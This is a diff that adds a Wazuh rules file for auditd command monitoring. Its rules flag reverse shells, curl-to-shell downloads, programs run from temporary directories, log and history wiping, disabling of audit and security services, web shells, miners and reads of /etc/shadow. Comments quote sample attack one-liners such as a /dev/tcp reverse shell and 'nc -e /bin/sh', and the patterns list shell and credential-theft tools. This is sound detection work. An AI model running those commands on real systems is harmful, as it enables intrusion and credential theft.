@@ -1,0 +1,228 @@
+<!--
+  Command monitoring (auditd). Custom rule IDs 100750-100799.
+  Install: /var/ossec/etc/rules/0860-command_rules.xml (master and workers).
+  The file name must sort AFTER 0850 (Wazuh loads built-in and custom rule files together, in
+  name order): rules here hang under the built-in 92600 from 0850-audit_rules.xml.
+  Agents: auditd with scripts/linux-agent/audit/wazuh.rules, and the localfile
+  /var/log/audit/audit.log (log_format audit) in the agent configuration.
+
+  How it works
+  - Wazuh's built-in rule 80792 ("Audit: Command", level 3) fires for every program started under
+    the key audit-wazuh-c. One SSH login alone starts ~60 programs (motd scripts), so:
+      100750 (level 2, no alert) takes every command,
+      100751 (level 3) keeps the commands typed in a terminal (tty=pts*): the person's trail,
+      100752+ (children of both) pick out the dangerous ones.
+  - Wazuh's built-in rule 92600 (level 0) takes every python command before 80792: the rules
+    for python code (100754, 100759) also hang under 92600/92601.
+  - auditd hex-encodes an argument that contains a space or a special character
+    (bash -c '...', python -c '...'), and Wazuh does not decode it. The full command line is also
+    in the event as proctitle=<hex> (arguments separated by 00, cut at 128 bytes). The rules that
+    look for code inside arguments therefore match the plain text OR its hex form, e.g.
+    /dev/tcp/ = 2F6465762F7463702F.
+  - Same for reads of /etc/shadow (80784): 100770 takes all of them (login tools read it all the
+    time), 100771 keeps the reads by ordinary programs.
+-->
+
+<group name="audit,audit_command_monitoring,">
+
+  <!-- ===== All commands ===== -->
+
+  <rule id="100750" level="2">
+    <if_sid>80792</if_sid>
+    <description>Audit: command $(audit.exe) (auid $(audit.auid)).</description>
+    <group>audit_command,</group>
+  </rule>
+
+  <rule id="100751" level="3">
+    <if_sid>100750</if_sid>
+    <match>tty=pts</match>
+    <description>Audit: command typed in a terminal by $(audit.auid): $(audit.exe).</description>
+    <group>audit_command,audit_terminal,</group>
+  </rule>
+
+  <!-- ===== Reverse shells and remote code ===== -->
+
+  <!-- bash -i >& /dev/tcp/10.0.0.1/4444 0>&1 and the like (in bash -c, the hex form) -->
+  <rule id="100752" level="12">
+    <if_sid>100750,100751</if_sid>
+    <match type="pcre2">/dev/(tcp|udp)/|2F6465762F(746370|756470)2F</match>
+    <description>Audit: reverse shell: $(audit.exe) uses /dev/tcp or /dev/udp (auid $(audit.auid)).</description>
+    <mitre><id>T1059.004</id></mitre>
+    <group>audit_command,reverse_shell,</group>
+  </rule>
+
+  <!-- nc -e /bin/sh host port, ncat -c ..., socat exec:/bin/sh tcp:host:port -->
+  <rule id="100753" level="12">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.command" type="pcre2">^(nc|ncat|netcat|nc\.traditional|nc\.openbsd|socat)$</field>
+    <match type="pcre2">a\d+="(-e|-c|--exec|--sh-exec|(?i:exec|system):[^"]*)"</match>
+    <description>Audit: reverse shell: $(audit.command) started with a program to run (auid $(audit.auid)).</description>
+    <mitre><id>T1059.004</id></mitre>
+    <group>audit_command,reverse_shell,</group>
+  </rule>
+
+  <!-- python -c 'import socket,subprocess,os;...', perl -e 'use Socket;...', php -r '$s=fsockopen(...)' -->
+  <rule id="100754" level="12">
+    <if_sid>100750,100751,92600,92601</if_sid>
+    <field name="audit.exe" type="pcre2">/(python[0-9.]*|perl[0-9.]*|php[0-9.]*|ruby[0-9.]*|lua[0-9.]*)$</field>
+    <match type="pcre2">(?i)socket|fsockopen|736F636B6574|66736F636B6F70656E</match>
+    <description>Audit: reverse shell: $(audit.exe) runs inline code that opens a network socket (auid $(audit.auid)).</description>
+    <mitre><id>T1059.006</id></mitre>
+    <group>audit_command,reverse_shell,</group>
+  </rule>
+
+  <!-- curl ... | sh, wget -qO- ... | bash (inside a sh -c / bash -c argument) -->
+  <rule id="100755" level="10">
+    <if_sid>100750,100751</if_sid>
+    <match type="pcre2">(curl|wget)[^"]*\|\s*(ba|da|z)?sh\b|(6375726C|77676574)(?:[0-9A-F]{2})*?7C(?:20)*(?:6261|6461|7A)?7368</match>
+    <description>Audit: script downloaded and run directly (curl/wget piped into a shell) (auid $(audit.auid)).</description>
+    <mitre><id>T1105</id><id>T1059.004</id></mitre>
+    <group>audit_command,download_execute,</group>
+  </rule>
+
+  <!-- ===== Programs run from temporary directories ===== -->
+
+  <rule id="100756" level="10">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.exe" type="pcre2">^"?/(tmp|var/tmp|dev/shm)/</field>
+    <description>Audit: program run from a temporary directory: $(audit.exe) (auid $(audit.auid)).</description>
+    <mitre><id>T1059</id><id>T1204.002</id></mitre>
+    <group>audit_command,tmp_execution,</group>
+  </rule>
+
+  <!-- a script there (sh /tmp/x.sh, or ./x.sh with a #! line): the program is the interpreter,
+       the script is the file name -->
+  <rule id="100757" level="10">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.file.name" type="pcre2">^"?/(tmp|var/tmp|dev/shm)/</field>
+    <description>Audit: script run from a temporary directory: $(audit.file.name) (auid $(audit.auid)).</description>
+    <mitre><id>T1059.004</id></mitre>
+    <group>audit_command,tmp_execution,</group>
+  </rule>
+
+  <!-- sh /tmp/x.sh, python3 /dev/shm/x.py: the script is an argument of the interpreter -->
+  <rule id="100759" level="10">
+    <if_sid>100750,100751,92600,92601</if_sid>
+    <field name="audit.exe" type="pcre2">/(sh|bash|dash|zsh|ksh|python[0-9.]*|perl[0-9.]*|php[0-9.]*|ruby[0-9.]*)$</field>
+    <match type="pcre2">a\d+="/(tmp|var/tmp|dev/shm)/[^"]+"</match>
+    <description>Audit: script run from a temporary directory by $(audit.exe) (auid $(audit.auid)).</description>
+    <mitre><id>T1059</id></mitre>
+    <group>audit_command,tmp_execution,</group>
+  </rule>
+
+  <!-- chmod +x /tmp/x, chmod 755 /dev/shm/x -->
+  <rule id="100758" level="8">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.command">^chmod$</field>
+    <field name="audit.execve.a1" type="pcre2">x|^[0-7]*[1357][0-7]{0,2}$</field>
+    <field name="audit.execve.a2" type="pcre2">^/(tmp|var/tmp|dev/shm)/</field>
+    <description>Audit: file in a temporary directory made executable: $(audit.execve.a2) (auid $(audit.auid)).</description>
+    <mitre><id>T1222.002</id></mitre>
+    <group>audit_command,tmp_execution,</group>
+  </rule>
+
+  <!-- ===== Covering tracks ===== -->
+
+  <rule id="100760" level="10">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.command" type="pcre2">^(truncate|shred|rm|unlink|wipe|srm)$</field>
+    <match type="pcre2">a\d+="/var/log/|2F7661722F6C6F672F</match>
+    <description>Audit: log files deleted or emptied with $(audit.command) (auid $(audit.auid)).</description>
+    <mitre><id>T1070.002</id></mitre>
+    <group>audit_command,log_tampering,</group>
+  </rule>
+
+  <rule id="100761" level="8">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.command" type="pcre2">^(truncate|shred|rm|unlink|ln|wipe|srm)$</field>
+    <match type="pcre2">_history"|5F686973746F7279</match>
+    <description>Audit: shell history deleted or redirected with $(audit.command) (auid $(audit.auid)).</description>
+    <mitre><id>T1070.003</id></mitre>
+    <group>audit_command,log_tampering,</group>
+  </rule>
+
+  <!-- auditctl -D (delete all rules), auditctl -e 0 (disable auditing) -->
+  <rule id="100762" level="12">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.command">^auditctl$</field>
+    <match type="pcre2">a\d+="-D"|a\d+="-e" a\d+="0"</match>
+    <description>Audit: auditing disabled or its rules deleted (auditctl) (auid $(audit.auid)).</description>
+    <mitre><id>T1562.012</id></mitre>
+    <group>audit_command,defense_evasion,</group>
+  </rule>
+
+  <!-- systemctl stop|disable|mask|kill auditd / wazuh-agent / clamav ..., service auditd stop -->
+  <rule id="100763" level="12">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.command" type="pcre2">^(systemctl|service)$</field>
+    <match type="pcre2">a\d+="(stop|disable|mask|kill)"(?: a\d+="[^"]*")*? a\d+="(auditd|wazuh-agent|clamav-daemon|clamav-clamonacc|clamav-freshclam|apparmor|rsyslog|systemd-journald)(\.service)?"|a1="(auditd|wazuh-agent|clamav-daemon|clamav-clamonacc|apparmor|rsyslog)" a2="stop"</match>
+    <description>Audit: security service stopped or disabled with $(audit.command) (auid $(audit.auid)).</description>
+    <mitre><id>T1562.001</id></mitre>
+    <group>audit_command,defense_evasion,</group>
+  </rule>
+
+  <!-- ===== Other ===== -->
+
+  <!-- Programs started by the web server account: what a web shell runs -->
+  <rule id="100765" level="10">
+    <if_sid>100750,100751</if_sid>
+    <field name="audit.euid">^33$</field>
+    <description>Audit: the web server account (www-data) ran $(audit.exe): possible web shell.</description>
+    <mitre><id>T1505.003</id></mitre>
+    <group>audit_command,web_shell,</group>
+  </rule>
+
+  <rule id="100766" level="12">
+    <if_sid>100750,100751</if_sid>
+    <match type="pcre2">(?i)xmrig|cpuminer|minerd|stratum\+(tcp|ssl)|786D726967|7374726174756D2B</match>
+    <description>Audit: cryptocurrency miner started: $(audit.exe) (auid $(audit.auid)).</description>
+    <mitre><id>T1496</id></mitre>
+    <group>audit_command,cryptominer,</group>
+  </rule>
+
+  <!-- ===== Password hashes (/etc/shadow, /etc/gshadow) ===== -->
+
+  <rule id="100770" level="2">
+    <if_sid>80784</if_sid>
+    <description>Audit: $(audit.file.name) read by $(audit.exe).</description>
+    <group>audit_watch_read,</group>
+  </rule>
+
+  <rule id="100771" level="10">
+    <if_sid>100770</if_sid>
+    <field name="audit.exe" type="pcre2">/(cat|tac|less|more|head|tail|cp|mv|dd|tar|rsync|scp|vi|vim|vim\.basic|vim\.tiny|nano|grep|strings|base64|xxd|od|hexdump|python[0-9.]*|perl[0-9.]*|php[0-9.]*|ruby[0-9.]*|unshadow|john)$</field>
+    <description>Audit: password hashes $(audit.file.name) read by $(audit.exe) (auid $(audit.auid)).</description>
+    <mitre><id>T1003.008</id></mitre>
+    <group>audit_watch_read,credential_access,</group>
+  </rule>
+
+  <!-- ===== Kernel modules (key audit-wazuh-kmod, not in Wazuh's audit-keys list) ===== -->
+
+  <rule id="100775" level="8">
+    <if_sid>80700</if_sid>
+    <field name="audit.key">^audit-wazuh-kmod$</field>
+    <description>Audit: kernel module loaded or removed by $(audit.exe) (auid $(audit.auid)).</description>
+    <mitre><id>T1547.006</id></mitre>
+    <group>audit_kernel_module,</group>
+  </rule>
+
+  <!-- hardware detection at boot and hot-plug (udev) -->
+  <rule id="100776" level="2">
+    <if_sid>100775</if_sid>
+    <field name="audit.exe" type="pcre2">^"?/(usr/)?lib/systemd/systemd-(udevd|modules-load)"?$|^"?/usr/bin/udevadm"?$</field>
+    <description>Audit: kernel module loaded by $(audit.exe) (boot / hot-plug).</description>
+    <group>audit_kernel_module,</group>
+  </rule>
+
+  <!-- ===== Changes to the audit configuration (/etc/audit, /etc/audisp) ===== -->
+
+  <rule id="100780" level="8">
+    <if_sid>80781,80782</if_sid>
+    <field name="audit.key">^audit-wazuh-w$</field>
+    <field name="audit.file.name" type="pcre2">^"?/etc/(audit|audisp)/</field>
+    <description>Audit: audit configuration changed: $(audit.file.name) by $(audit.exe) (auid $(audit.auid)).</description>
+    <mitre><id>T1562.012</id></mitre>
+    <group>audit_watch_write,defense_evasion,</group>
+  </rule>
+
+</group>
